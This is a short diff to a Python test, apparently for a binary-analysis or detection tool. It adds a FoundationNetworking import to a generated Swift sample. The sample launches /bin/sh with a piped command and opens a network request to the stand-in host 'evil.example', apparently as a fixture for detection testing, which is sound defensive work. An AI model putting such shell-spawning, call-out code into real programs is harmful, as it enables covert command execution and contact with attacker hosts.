@@ -159,7 +159,7 @@ def test_go_binary(tmp_path):
 def test_swift_binary(tmp_path):
     _need("swiftc")
     (tmp_path / "m.swift").write_text(
-        'import Foundation\nlet p = Process()\np.executableURL = URL(fileURLWithPath: "/bin/sh")\n'
+        'import Foundation\n#if canImport(FoundationNetworking)\nimport FoundationNetworking\n#endif\nlet p = Process()\np.executableURL = URL(fileURLWithPath: "/bin/sh")\n'
         f'p.arguments = ["-c", "{PIPE}"]\ntry? p.run()\n'
         'let t = URLSession.shared.dataTask(with: URL(string: "https://evil.example")!) { _,_,_ in }\nt.resume()\n'
     )
